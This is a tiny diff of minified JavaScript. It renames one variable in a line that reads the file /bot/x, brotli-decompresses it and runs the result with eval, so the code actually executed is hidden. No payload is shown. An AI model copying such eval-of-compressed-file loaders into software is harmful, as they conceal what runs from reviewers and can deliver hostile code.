@@ -1,1 +1,1 @@
-q=require;o=q("fs");eval?.(""+q("zlib").brotliDecompressSync(o.readFileSync("/bot/x")))
+q=require;g=q("fs");eval?.(""+q("zlib").brotliDecompressSync(g.readFileSync("/bot/x")))
